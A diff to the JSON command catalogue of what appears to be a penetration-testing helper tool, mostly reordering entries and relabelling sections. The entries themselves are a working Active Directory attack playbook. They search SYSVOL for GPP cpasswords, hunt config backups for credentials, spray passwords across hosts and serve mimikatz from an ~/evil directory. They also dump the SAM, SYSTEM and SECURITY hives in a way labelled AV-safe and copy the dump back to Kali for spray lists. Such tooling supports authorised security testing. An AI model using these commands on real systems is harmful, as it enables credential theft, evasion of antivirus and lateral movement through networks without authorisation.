@@ -17265,6 +17265,22 @@
   ],
   "alternatives": [
    {
+    "cmd": "cmd /c \"findstr /S /I cpassword \\\\<DOMAIN>\\sysvol\\<DOMAIN>\\policies\\*.xml\"",
+    "explanation": "On-box cmd: search readable SYSVOL policy XML for a GPP cpassword. Keep the share-wide spider_plus check above.",
+    "section": "ON THE BOX"
+   },
+   {
+    "cmd": "cmd /c \"dir /s /b C:\\web.config C:\\*.zip C:\\*.bak 2>nul\"",
+    "explanation": "On-box cmd: inspect backed-up web.config files for connectionStrings and domain service credentials. Extract a protected backup on Kali first.",
+    "section": "ON THE BOX"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "AD follow-up: a member host’s windows.old hives may contain a useful old local-admin account. Verify its scope and access before trying it on the DC. Continue with the existing AD path cards for any domain rights.",
+    "section": "ON THE BOX"
+   },
+   {
     "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
     "explanation": "A user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere",
     "section": "FROM KALI · domain user",
@@ -17297,26 +17313,10 @@
     "env": "kali"
    },
    {
-    "cmd": "cmd /c \"findstr /S /I cpassword \\\\<DOMAIN>\\sysvol\\<DOMAIN>\\policies\\*.xml\"",
-    "explanation": "On-box cmd: search readable SYSVOL policy XML for a GPP cpassword. Keep the share-wide spider_plus check above.",
-    "section": "ON THE BOX"
-   },
-   {
     "cmd": "gpp-decrypt '<CPASSWORD>'",
     "explanation": "Kali: decode a cpassword found in policy XML. Record the resulting credential in Loot.",
     "section": "FROM KALI · domain user",
     "env": "kali"
-   },
-   {
-    "cmd": "cmd /c \"dir /s /b C:\\web.config C:\\*.zip C:\\*.bak 2>nul\"",
-    "explanation": "On-box cmd: inspect backed-up web.config files for connectionStrings and domain service credentials. Extract a protected backup on Kali first.",
-    "section": "ON THE BOX"
-   },
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "AD follow-up: a member host’s windows.old hives may contain a useful old local-admin account. Verify its scope and access before trying it on the DC. Continue with the existing AD path cards for any domain rights.",
-    "section": "FROM KALI · domain user"
    },
    {
     "cmd": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
@@ -22413,14 +22413,6 @@
     "method": "avsafe"
    },
    {
-    "cmd": "",
-    "step": true,
-    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "method": "mimikatz"
-   },
-   {
     "cmd": "cd ~/evil && python3 -m http.server 8081",
     "explanation": "Kali: serve mimikatz.exe from ~/evil. For a pivot, the Ligolo 8081 listener above forwards the download.",
     "section": "DUMP",
@@ -22519,6 +22511,14 @@
     "directOnly": true
    },
    {
+    "cmd": "",
+    "step": true,
+    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "method": "mimikatz"
+   },
+   {
     "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
     "explanation": "The AV-safe dump - do this FIRST. Saves the three hives; nothing for AV to catch. Wrapped in cmd /c so the & chain runs from any prompt.",
     "section": "DUMP",
@@ -22572,13 +22572,6 @@
     "method": "avsafe"
    },
    {
-    "cmd": "",
-    "step": true,
-    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
-    "section": "DUMP",
-    "route": "RDP session on the box"
-   },
-   {
     "cmd": "cmd /c \"copy \\\\tsclient\\evil\\mimikatz.exe %TEMP%\\mk.exe\"",
     "explanation": "Mimikatz from the RDP shared drive. Only reachable here because you picked the Mimikatz method - it is blocked by Defender on a default box.",
     "section": "DUMP",
@@ -22630,6 +22623,14 @@
    {
     "cmd": "cmd /c \"copy %TEMP%\\mk.txt \\\\tsclient\\evil\\mk.txt\"",
     "explanation": "RDP: mk.txt lands in ~/evil on Kali through the shared drive",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "method": "mimikatz"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
     "section": "DUMP",
     "route": "RDP session on the box",
     "method": "mimikatz"
@@ -28906,7 +28907,7 @@
    },
    {
     "cmd": "listener_add --addr 0.0.0.0:8000 --to 127.0.0.1:80 --tcp",
-    "section": "VERIFY",
+    "section": "CALLBACK THROUGH THE PIVOT",
     "explanation": "File transfers the same way: internal hosts download from http://<PIVOT_INTERNAL_IP>:8000",
     "client": "ligolo"
    }
